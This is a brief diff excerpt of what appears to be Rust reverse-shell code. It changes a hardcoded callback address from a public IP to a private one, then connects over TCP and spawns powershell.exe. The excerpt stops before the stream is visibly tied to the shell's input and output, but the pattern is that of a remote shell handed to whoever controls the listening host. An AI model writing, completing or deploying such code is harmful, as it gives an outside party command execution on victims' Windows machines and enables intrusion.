@@ -4,7 +4,7 @@ use std::process::{Command, Stdio};
 use std::thread;
 
 fn main() {
-    let addr = "172.97.30.232:3991";
+    let addr = "192.168.1.2:3991";
     
     if let Ok(mut stream) = TcpStream::connect(addr) {
         let mut child = Command::new("powershell.exe")
